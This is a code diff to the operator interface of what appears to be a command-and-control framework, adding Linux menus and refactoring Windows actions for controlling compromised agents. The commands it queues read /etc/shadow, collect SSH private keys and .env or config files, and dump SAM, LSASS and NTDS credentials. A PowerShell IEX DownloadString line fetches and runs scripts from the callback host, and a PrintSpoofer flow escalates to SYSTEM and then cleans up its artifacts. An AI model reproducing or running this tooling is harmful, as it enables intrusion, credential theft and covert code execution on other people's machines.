@@ -195,6 +195,88 @@ export function AgentsPanel() {
     if (!contextMenu) return [];
     const agent = agents.find((a) => a.id === contextMenu.agentId);
     if (!agent) return [];
+    const isLinux = agent.os === "linux";
+    const enqueue = async (cmd: string, label?: string) => {
+      try {
+        const client = new ParadigmClient(serverUrl, token);
+        await client.enqueue(agent.id, cmd);
+        addToast(`${label || cmd} sent to ${agent.username}@${agent.hostname}`, "info");
+      } catch { /* socket handles it */ }
+    };
+
+    // Platform-specific recon items
+    const reconItems: ContextMenuItem[] = isLinux ? [
+      { label: "Get processes", icon: <List size={12} />, onClick: () => enqueue("ps auxf", "Get processes") },
+      { label: "Get netstat", icon: <Network size={12} />, onClick: () => enqueue("ss -tlnp", "Get netstat") },
+      { label: "Get services", icon: <Cog size={12} />, onClick: () => enqueue("systemctl list-units --type=service --state=running --no-pager", "Get services") },
+      { label: "Get crontabs", icon: <CalendarClock size={12} />, onClick: () => enqueue("for u in $(cut -f1 -d: /etc/passwd); do echo \"=== $u ===\"; crontab -l -u $u 2>/dev/null; done; cat /etc/crontab 2>/dev/null; ls -la /etc/cron.* 2>/dev/null", "Get crontabs") },
+      { label: "Get privileges", icon: <Shield size={12} />, onClick: () => enqueue("id && sudo -l 2>/dev/null", "Get privileges") },
+      { label: "SUID binaries", icon: <Shield size={12} />, onClick: () => enqueue("find / -perm -4000 -type f 2>/dev/null", "SUID binaries") },
+      { label: "File browser", icon: <FolderOpen size={12} />, onClick: async () => {
+          const startPath = agent.cwd || "/";
+          useActionTabStore.getState().initFileBrowser(agent.id, startPath);
+          await enqueue(buildLsCommand(startPath), "File browser");
+        },
+      },
+    ] : [
+      { label: "Get processes", icon: <List size={12} />, onClick: () => enqueue("tasklist /V", "Get processes") },
+      { label: "Get netstat", icon: <Network size={12} />, onClick: () => enqueue("netstat -ano", "Get netstat") },
+      { label: "Get services", icon: <Cog size={12} />, onClick: () => enqueue("Get-CimInstance Win32_Service | Select-Object Name,DisplayName,State,PathName,ProcessId | ConvertTo-Csv -NoTypeInformation", "Get services") },
+      { label: "Get scheduled tasks", icon: <CalendarClock size={12} />, onClick: () => enqueue("schtasks /query /fo CSV /v", "Get scheduled tasks") },
+      { label: "Get privileges", icon: <Shield size={12} />, onClick: () => enqueue("whoami /priv", "Get privileges") },
+      { label: "File browser", icon: <FolderOpen size={12} />, onClick: async () => {
+          const startPath = agent.cwd || "C:\\";
+          useActionTabStore.getState().initFileBrowser(agent.id, startPath);
+          const client = new ParadigmClient(serverUrl, token);
+          await Promise.all([
+            client.enqueue(agent.id, buildLsCommand(startPath)),
+            client.enqueue(agent.id, buildDrivesCommand()),
+          ]);
+          addToast(`File browser opened for ${agent.username}@${agent.hostname}`, "info");
+        },
+      },
+      { label: "Snaffler scan", icon: <Search size={12} />, onClick: () => setSnafflerScanAgent(agent.id) },
+    ];
+
+    // Platform-specific credential items
+    const credentialItems: ContextMenuItem[] = isLinux ? [
+      { label: "Read /etc/shadow", icon: <Database size={12} />, color: "var(--warning)", onClick: () => enqueue("cat /etc/shadow 2>/dev/null || echo 'Permission denied'", "Read shadow") },
+      { label: "SSH keys", icon: <Key size={12} />, color: "var(--warning)", onClick: () => enqueue("find / -name id_rsa -o -name id_ed25519 -o -name id_ecdsa 2>/dev/null | while read f; do echo \"=== $f ===\"; cat \"$f\"; done", "SSH keys") },
+      { label: "Interesting files", icon: <Search size={12} />, color: "var(--warning)", onClick: () => enqueue("find / -name '*.conf' -o -name '*.config' -o -name '*.ini' -o -name '.env' -o -name 'wp-config.php' 2>/dev/null | head -50", "Interesting files") },
+    ] : [
+      { label: "Dump SAM", icon: <Database size={12} />, color: "var(--warning)", onClick: () => setDumpHashesAgent(agent.id) },
+      { label: "Dump LSASS", icon: <Zap size={12} />, color: "var(--error)", onClick: () => setDumpLsassAgent(agent.id) },
+      { label: "Dump NTDS", icon: <Database size={12} />, color: "var(--error)", onClick: () => setDumpNtdsAgent(agent.id) },
+    ];
+
+    // Platform-specific priv esc items
+    const privEscItems: ContextMenuItem[] = isLinux ? [
+      { label: "sudo -l", icon: <ArrowUpCircle size={12} />, color: "var(--warning)", onClick: () => enqueue("sudo -l 2>&1", "sudo -l") },
+      { label: "SUID/SGID", icon: <ArrowUpCircle size={12} />, color: "var(--warning)", onClick: () => enqueue("find / -perm -4000 -o -perm -2000 -type f 2>/dev/null", "SUID/SGID") },
+      { label: "Capabilities", icon: <Shield size={12} />, color: "var(--warning)", onClick: () => enqueue("getcap -r / 2>/dev/null", "Capabilities") },
+      { label: "Writable /etc/passwd", icon: <Shield size={12} />, color: "var(--error)", onClick: () => enqueue("ls -la /etc/passwd /etc/shadow 2>/dev/null; test -w /etc/passwd && echo 'WRITABLE: /etc/passwd' || echo 'not writable'", "Check /etc/passwd") },
+    ] : [
+      { label: "PrintSpoofer (SeImpersonate)", icon: <ArrowUpCircle size={12} />, color: "var(--warning)", onClick: () => setPrintSpooferAgent(agent.id) },
+    ];
+
+    // Scripts submenu (Windows PowerShell only)
+    const scriptItems: ContextMenuItem[] = (!isLinux && scripts.length > 0) ? [{
+      label: "Scripts",
+      icon: <Code size={12} />,
+      children: scripts.map((s) => ({
+        label: s.name.replace(/\.ps1$/i, ""),
+        icon: <Code size={12} />,
+        onClick: () => {
+          const lsnr = listeners.find((l) => l.id === agent.listener_id);
+          if (!lsnr) { addToast("No listener found for this agent", "error"); return; }
+          const proto = lsnr.tls ? "https" : "http";
+          const url = `${proto}://${lsnr.callback_host}:${lsnr.callback_port}/scripts/${s.name}`;
+          const cmd = `IEX (New-Object Net.WebClient).DownloadString('${url}')`;
+          enqueue(cmd, `Script "${s.name}"`);
+        },
+      })),
+    }] : [];
+
     return [
       {
         label: "Select agent",
@@ -217,154 +299,10 @@ export function AgentsPanel() {
         label: "Actions",
         icon: <Zap size={12} />,
         children: [
-          {
-            label: "Recon",
-            icon: <Search size={12} />,
-            children: [
-              {
-                label: "Get processes",
-                icon: <List size={12} />,
-                onClick: async () => {
-                  try {
-                    const client = new ParadigmClient(serverUrl, token);
-                    await client.enqueue(agent.id, "tasklist /V");
-                    addToast(`Get processes sent to ${agent.username}@${agent.hostname}`, "info");
-                  } catch { /* socket handles it */ }
-                },
-              },
-              {
-                label: "Get netstat",
-                icon: <Network size={12} />,
-                onClick: async () => {
-                  try {
-                    const client = new ParadigmClient(serverUrl, token);
-                    await client.enqueue(agent.id, "netstat -ano");
-                    addToast(`Get netstat sent to ${agent.username}@${agent.hostname}`, "info");
-                  } catch { /* socket handles it */ }
-                },
-              },
-              {
-                label: "Get services",
-                icon: <Cog size={12} />,
-                onClick: async () => {
-                  try {
-                    const client = new ParadigmClient(serverUrl, token);
-                    await client.enqueue(agent.id, "Get-CimInstance Win32_Service | Select-Object Name,DisplayName,State,PathName,ProcessId | ConvertTo-Csv -NoTypeInformation");
-                    addToast(`Get services sent to ${agent.username}@${agent.hostname}`, "info");
-                  } catch { /* socket handles it */ }
-                },
-              },
-              {
-                label: "Get scheduled tasks",
-                icon: <CalendarClock size={12} />,
-                onClick: async () => {
-                  try {
-                    const client = new ParadigmClient(serverUrl, token);
-                    await client.enqueue(agent.id, "schtasks /query /fo CSV /v");
-                    addToast(`Get scheduled tasks sent to ${agent.username}@${agent.hostname}`, "info");
-                  } catch { /* socket handles it */ }
-                },
-              },
-              {
-                label: "Get privileges",
-                icon: <Shield size={12} />,
-                onClick: async () => {
-                  try {
-                    const client = new ParadigmClient(serverUrl, token);
-                    await client.enqueue(agent.id, "whoami /priv");
-                    addToast(`Get privileges sent to ${agent.username}@${agent.hostname}`, "info");
-                  } catch { /* socket handles it */ }
-                },
-              },
-              {
-                label: "File browser",
-                icon: <FolderOpen size={12} />,
-                onClick: async () => {
-                  const startPath = agent.cwd || "C:\\";
-                  useActionTabStore.getState().initFileBrowser(agent.id, startPath);
-                  try {
-                    const client = new ParadigmClient(serverUrl, token);
-                    await Promise.all([
-                      client.enqueue(agent.id, buildLsCommand(startPath)),
-                      client.enqueue(agent.id, buildDrivesCommand()),
-                    ]);
-                    addToast(`File browser opened for ${agent.username}@${agent.hostname}`, "info");
-                  } catch { /* socket handles it */ }
-                },
-              },
-              {
-                label: "Snaffler scan",
-                icon: <Search size={12} />,
-                onClick: () => setSnafflerScanAgent(agent.id),
-              },
-            ],
-          },
-          {
-            label: "Credentials",
-            icon: <Key size={12} />,
-            color: "var(--warning)",
-            children: [
-              {
-                label: "Dump SAM",
-                icon: <Database size={12} />,
-                color: "var(--warning)",
-                onClick: () => setDumpHashesAgent(agent.id),
-              },
-              {
-                label: "Dump LSASS",
-                icon: <Zap size={12} />,
-                color: "var(--error)",
-                onClick: () => setDumpLsassAgent(agent.id),
-              },
-              {
-                label: "Dump NTDS",
-                icon: <Database size={12} />,
-                color: "var(--error)",
-                onClick: () => setDumpNtdsAgent(agent.id),
-              },
-            ],
-          },
-          {
-            label: "Priv Esc",
-            icon: <ArrowUpCircle size={12} />,
-            color: "var(--warning)",
-            children: [
-              {
-                label: "PrintSpoofer (SeImpersonate)",
-                icon: <ArrowUpCircle size={12} />,
-                color: "var(--warning)",
-                onClick: () => setPrintSpooferAgent(agent.id),
-              },
-            ],
-          },
-          ...(scripts.length > 0
-            ? [
-                {
-                  label: "Scripts",
-                  icon: <Code size={12} />,
-                  children: scripts.map((s) => ({
-                    label: s.name.replace(/\.ps1$/i, ""),
-                    icon: <Code size={12} />,
-                    onClick: () => {
-                      const lsnr = listeners.find((l) => l.id === agent.listener_id);
-                      if (!lsnr) {
-                        addToast("No listener found for this agent", "error");
-                        return;
-                      }
-                      const proto = lsnr.tls ? "https" : "http";
-                      const url = `${proto}://${lsnr.callback_host}:${lsnr.callback_port}/scripts/${s.name}`;
-                      const cmd = `IEX (New-Object Net.WebClient).DownloadString('${url}')`;
-                      const client = new ParadigmClient(serverUrl, token);
-                      client.enqueue(agent.id, cmd).then(() => {
-                        addToast(`Script "${s.name}" queued`, "success");
-                      }).catch(() => {
-                        addToast(`Failed to queue script "${s.name}"`, "error");
-                      });
-                    },
-                  })),
-                },
-              ]
-            : []),
+          { label: "Recon", icon: <Search size={12} />, children: reconItems },
+          { label: "Credentials", icon: <Key size={12} />, color: "var(--warning)", children: credentialItems },
+          { label: "Priv Esc", icon: <ArrowUpCircle size={12} />, color: "var(--warning)", children: privEscItems },
+          ...scriptItems,
           {
             label: "Agent",
             icon: <Settings size={12} />,
@@ -380,9 +318,7 @@ export function AgentsPanel() {
                     if (!file) return;
                     const sizeMB = file.size / (1024 * 1024);
                     if (sizeMB > UPLOAD_SIZE_WARN_MB) {
-                      if (!window.confirm(`File is ${sizeMB.toFixed(1)} MB. Uploads over ${UPLOAD_SIZE_WARN_MB} MB may be slow or fail. Continue?`)) {
-                        return;
-                      }
+                      if (!window.confirm(`File is ${sizeMB.toFixed(1)} MB. Uploads over ${UPLOAD_SIZE_WARN_MB} MB may be slow or fail. Continue?`)) return;
                     }
                     try {
                       const buf = await file.arrayBuffer();
@@ -390,8 +326,8 @@ export function AgentsPanel() {
                       let binary = "";
                       for (let i = 0; i < bytes.length; i++) binary += String.fromCharCode(bytes[i]);
                       const base64 = btoa(binary);
-                      const targetDir = agent.cwd || "C:\\";
-                      const remotePath = joinWindowsPath(targetDir, file.name);
+                      const targetDir = agent.cwd || (isLinux ? "/tmp" : "C:\\");
+                      const remotePath = isLinux ? `${targetDir}/${file.name}` : joinWindowsPath(targetDir, file.name);
                       const client = new ParadigmClient(serverUrl, token);
                       await client.enqueue(agent.id, buildUploadCommand(remotePath, base64));
                       addToast("Upload job queued", "success");
@@ -991,6 +927,18 @@ export function AgentsPanel() {
                 const writeStagerResult = await waitForJob(writeStagerJob.id, jobTimeout);
                 if (writeStagerResult.ok === false) throw new Error("Failed to write stager: " + (writeStagerResult.result || ""));
 
+                // Track all artifacts written to target for cleanup
+                const artifacts: string[] = [stagerBat];
+                const samplePath = `${config.tempDir}\\SpoolSample.exe`;
+                const spooferPath = `${config.tempDir}\\PrintSpooferLocal.exe`;
+
+                const toB64 = (buf: ArrayBuffer) => {
+                  const bytes = new Uint8Array(buf);
+                  let bin = "";
+                  for (let i = 0; i < bytes.length; i++) bin += String.fromCharCode(bytes[i]);
+                  return btoa(bin);
+                };
+
                 try {
                   if (config.method === "memory") {
                     // ── In-memory: IEX the PS1 loaders ──
@@ -1023,20 +971,14 @@ export function AgentsPanel() {
                     // which corrupts the agent's process memory and kills the beacon.
                     // SpoolSample.exe is a tiny one-shot trigger that exits instantly.
                     addToast("PrintSpoofer: uploading trigger...", "info");
-                    const samplePath = `${config.tempDir}\\SpoolSample.exe`;
                     const sampleResp = await fetch(client.getPrintSpooferExeUrl("SpoolSample.exe"), {
                       headers: { Authorization: `Bearer ${token}` },
                     });
                     if (!sampleResp.ok) throw new Error("Failed to fetch SpoolSample.exe from server");
                     const sampleBuf = await sampleResp.arrayBuffer();
-                    const toB64 = (buf: ArrayBuffer) => {
-                      const bytes = new Uint8Array(buf);
-                      let bin = "";
-                      for (let i = 0; i < bytes.length; i++) bin += String.fromCharCode(bytes[i]);
-                      return btoa(bin);
-                    };
                     const dlTrigger = await client.enqueue(agent.id, buildUploadCommand(samplePath, toB64(sampleBuf)));
                     await waitForJob(dlTrigger.id, jobTimeout);
+                    artifacts.push(samplePath);
 
                     addToast("PrintSpoofer: triggering spooler coercion...", "info");
                     const hostname = agent.hostname || "localhost";
@@ -1048,17 +990,9 @@ export function AgentsPanel() {
                     const triggerJob = await client.enqueue(agent.id, triggerCmd);
                     await waitForJob(triggerJob.id, jobTimeout);
 
-                    // Clean up the trigger EXE after 60s
-                    setTimeout(() => {
-                      const cleanupClient = new ParadigmClient(serverUrl, token);
-                      cleanupClient.enqueue(agent.id, `Remove-Item '${samplePath}' -Force -EA SilentlyContinue`).catch(() => {});
-                    }, 60000);
-
                   } else {
                     // ── On-disk: fetch EXEs via API, push to agent via base64 ──
                     addToast("PrintSpoofer: uploading binaries to target...", "info");
-                    const spooferPath = `${config.tempDir}\\PrintSpooferLocal.exe`;
-                    const samplePath = `${config.tempDir}\\SpoolSample.exe`;
 
                     // Fetch EXEs from server (operator-side), then push to agent
                     const [spooferResp, sampleResp] = await Promise.all([
@@ -1071,15 +1005,10 @@ export function AgentsPanel() {
                     ]);
                     if (!spooferResp.ok || !sampleResp.ok) throw new Error("Failed to fetch PrintSpoofer EXEs from server");
                     const [spooferBuf, sampleBuf] = await Promise.all([spooferResp.arrayBuffer(), sampleResp.arrayBuffer()]);
-                    const toB64 = (buf: ArrayBuffer) => {
-                      const bytes = new Uint8Array(buf);
-                      let bin = "";
-                      for (let i = 0; i < bytes.length; i++) bin += String.fromCharCode(bytes[i]);
-                      return btoa(bin);
-                    };
                     const dl1 = await client.enqueue(agent.id, buildUploadCommand(spooferPath, toB64(spooferBuf)));
                     const dl2 = await client.enqueue(agent.id, buildUploadCommand(samplePath, toB64(sampleBuf)));
                     await Promise.all([waitForJob(dl1.id, jobTimeout), waitForJob(dl2.id, jobTimeout)]);
+                    artifacts.push(spooferPath, samplePath);
 
                     // Start pipe server (--cmd points to the .bat)
                     addToast("PrintSpoofer: starting pipe server...", "info");
@@ -1093,32 +1022,23 @@ export function AgentsPanel() {
                     // Trigger coercion
                     addToast("PrintSpoofer: triggering spooler coercion...", "info");
                     const hostname = agent.hostname || "localhost";
-                                        // Extract the unique pipe name: \\.\pipe\NAME\pipe\spoolss → pipe/NAME
+                    // Extract the unique pipe name: \\.\pipe\NAME\pipe\spoolss → pipe/NAME
                     // The Spooler appends \pipe\spoolss itself when connecting back
                     const pipeParts = config.pipeName.replace("\\\\.\\pipe\\", "").replace(/\\pipe\\spoolss$/i, "");
                     const capturePipe = `pipe/${pipeParts}`;
                     const triggerCmd = `Start-Process '${samplePath}' -ArgumentList '${hostname}','${hostname}/${capturePipe}' -WindowStyle Hidden`;
                     const triggerJob = await client.enqueue(agent.id, triggerCmd);
                     await waitForJob(triggerJob.id, jobTimeout);
-
-                    // Cleanup EXEs + .bat after 60s — must wait for:
-                    // 1. SpoolSample to trigger coercion (instant)
-                    // 2. SYSTEM to connect to pipe (seconds)
-                    // 3. PrintSpoofer to impersonate and run cmd.exe /c .bat (seconds)
-                    // 4. .bat to spawn the stager powershell (seconds)
-                    setTimeout(() => {
-                      const cleanupClient = new ParadigmClient(serverUrl, token);
-                      cleanupClient.enqueue(agent.id, `Remove-Item '${spooferPath}','${samplePath}','${stagerBat}' -Force -EA SilentlyContinue`).catch(() => {});
-                    }, 60000);
                   }
                 } finally {
-                  // In-memory method: only the .bat needs cleanup
-                  if (config.method === "memory") {
-                    setTimeout(() => {
-                      const batClient = new ParadigmClient(serverUrl, token);
-                      batClient.enqueue(agent.id, `Remove-Item '${stagerBat}' -Force -EA SilentlyContinue`).catch(() => {});
-                    }, 60000);
-                  }
+                  // Cleanup ALL artifacts after 60s — covers both success and error paths.
+                  // Must wait for: SpoolSample trigger (instant) + SYSTEM pipe connect (seconds)
+                  // + PrintSpoofer impersonate + cmd.exe /c .bat (seconds) + stager spawn (seconds)
+                  const artifactList = artifacts.map((a) => `'${a}'`).join(",");
+                  setTimeout(() => {
+                    const cleanupClient = new ParadigmClient(serverUrl, token);
+                    cleanupClient.enqueue(agent.id, `Remove-Item ${artifactList} -Force -EA SilentlyContinue`).catch(() => {});
+                  }, 60000);
                 }
 
                 addToast("PrintSpoofer: coercion triggered — waiting for SYSTEM agent...", "success");
